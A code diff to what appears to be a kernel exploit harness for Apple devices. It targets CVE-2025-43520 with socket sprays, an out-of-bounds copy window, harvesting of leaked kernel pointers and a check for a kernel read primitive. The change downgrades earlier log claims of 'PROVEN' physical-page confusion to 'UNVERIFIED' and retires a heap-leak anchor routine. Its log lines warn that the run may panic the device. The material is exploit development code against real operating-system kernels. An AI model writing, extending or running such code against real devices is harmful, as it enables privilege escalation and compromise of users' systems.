@@ -270,10 +270,10 @@ static void *cs2_surf_churn_thread(void *arg) {
                     explicitArm ? "explicit arm file (lswkrw_arm.txt)"
                                 : "auto-license (calib hot set >= 8 on this device)",
                     wins);
-            cs2_log("[LSWORD-ARM] phys_oob copy confusion PROVEN on this train (calib WRONG crossings;");
-            cs2_log("[LSWORD-ARM] zero configd starvation across a dozen 400k-900k socket sprays).");
+            cs2_log("[LSWORD-ARM] UNVERIFIED copy27 hypothesis on patched train (CVE-2025-43520 contig hop-1 CLOSED/EINVAL).");
+            cs2_log("[LSWORD-ARM] Legacy calib WRONG/PARTIAL crossings are NOT proof of physical-page confusion (see p212 ground-truth audit).");
             cs2_log("[LSWORD-ARM] Firing copy27 PARTIAL-window HIT (mixed qwords, 8-try cap). hop-1 KEEP CLOSED.");
-            cs2_log("[LSWORD-ARM] look-for: oob HIT kind=PARTIAL cls=KERNEL POINTER, pcb_start_offset, kread32==0xfeedfacf.");
+            cs2_log("[LSWORD-ARM] look-for: oob HIT kind=PARTIAL cls=KERNEL POINTER with non-fill qwords; hasKread stays NO until kread32(kbase)==0xfeedfacf.");
             cs2_log("[LSWORD-ARM] PANIC POSSIBLE — one tap per fresh boot. Ladder prints = dial-finder.");
         } else {
             cs2_log("[-] SKIP: CVE-2025-43520 patched on this build train (18.7.2/26.1+), no LightSword license.");
@@ -285,34 +285,16 @@ static void *cs2_surf_churn_thread(void *arg) {
         }
     }
 
-    /* anchor-tag arm (2026-11-19): REAL same-boot heap leak from the board
-       leaks[] becomes the fil-tag fill. Zero = honest random-marker
-       fallback. Excluded from every kptr-shape classifier in the core. */
+    /* 2026-12-28 anchor disarm: heap-anchor "anchors" were never physical —
+       filling file/pc windows with real kernel heap VAs only polluted kptr
+       classifiers and fired P063/P159 inside the cs2 tap. Always use the
+       random non-pointer marker as fil tag. */
     {
-        /* auto-supply: thin board set -> one bounded P159 harvest tap first */
-        int nAvail = LabHeapAnchorHarvestIfThin(8);   /* 2026-11-20: the full 8-set (was 2 — the "only 2 anchored" receipt) */
-        uint64_t anchor = LabHeapAnchorSameBoot();
-        cs2_log("[anchor] same-boot anchor set: %d distinct%s", nAvail,
-                nAvail ? "" : " (harvest produced none this boot)");
-        if (anchor) {
-            uint64_t aset[8] = {0};
-            int an = LabHeapAnchorsSameBoot(8, aset);
-            memcpy(cs2_ctx.heap_anchors, aset, sizeof(aset));
-            cs2_ctx.heap_anchor_n = an;
-            cs2_ctx.heap_anchor = anchor;
-            cs2_ctx.heap_anchor_armed = 1;
-            cs2_log("[anchor] fil tag ARMED with same-boot heap leak 0x%llx (board leaks[]; own-page class only)",
-                    (unsigned long long)anchor);
-            cs2_log("[anchor] exclusion self-test: the running binary classifies its own fill %s "
-                    "(set=%d/8 loaded; OWN = classifiers safe, FOREIGN = rebuild required)",
-                    cs2_own_anchor(anchor) ? "OWN" : "FOREIGN -- BROKEN", an);
-        } else {
-            memset(cs2_ctx.heap_anchors, 0, sizeof(cs2_ctx.heap_anchors));
-            cs2_ctx.heap_anchor_n = 0;
-            cs2_ctx.heap_anchor = 0;
-            cs2_ctx.heap_anchor_armed = 0;
-            cs2_log("[anchor] no same-boot heap leak in board leaks[] — fil tag stays random-marker (honest)");
-        }
+        memset(cs2_ctx.heap_anchors, 0, sizeof(cs2_ctx.heap_anchors));
+        cs2_ctx.heap_anchor_n = 0;
+        cs2_ctx.heap_anchor = 0;
+        cs2_ctx.heap_anchor_armed = 0;
+        cs2_log("[anchor-retired] cs2 heap_anchor_armed=0 — fil tag uses random_marker only (no P159/P063 harvest)");
     }
 
     cs2_stop = 0;
